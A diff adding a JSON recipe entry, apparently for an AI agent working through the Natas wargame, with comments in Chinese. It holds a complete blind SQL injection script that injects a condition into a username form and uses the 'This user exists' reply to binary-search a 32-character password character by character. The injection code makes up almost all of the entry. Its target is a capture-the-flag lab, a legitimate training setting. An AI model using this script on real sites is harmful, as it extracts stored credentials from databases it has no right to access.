@@ -1,0 +1,7 @@
+{
+  "id": "natas-blind-exec",
+  "title": "Natas 盲注：exists oracle + substr 二分（Session 复用，单脚本 32 位）",
+  "purpose": "页面只有 username 表单、返回 This user exists/doesn't exist 时，避免弱模型写错 Basic Auth、用 30/60 秒超时跑 200+ 次请求而全部超时。",
+  "code": "# NATAS_BLIND_EXEC: 双引号 exists oracle + substr 二分，单脚本提取 32 位口令\nimport base64\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n\ndef exists(sql):\n    resp = session.post(BASE + \"index.php?debug=1\",\n                        data={\"username\": TARGET + '\" and ' + sql + '#'},\n                        timeout=20)\n    return \"This user exists\" in resp.text\n\n\npassword = \"\"\nfor pos in range(1, 33):\n    lo, hi = 32, 126\n    while lo < hi:\n        mid = (lo + hi) // 2\n        # 必须用 ASCII()：字符串 > 受 collation 影响（大小写不敏感/符号排序），会算错\n        cond = \"ASCII(substr(password,%d,1))>%d\" % (pos, mid)\n        if exists(cond):\n            lo = mid + 1\n        else:\n            hi = mid\n    password += chr(lo)\n    print(\"POS\", pos, password, flush=True)\n\nprint(\"RESULT:\", password, flush=True)\n",
+  "note": "只对 natas 模式、观察到 exists oracle 且源码只查 username（无 $_REQUEST['password']）时执行一次；目标用户名由当前关卡+1 推出。字符比较用 ASCII() 避免 collation 误差。"
+}
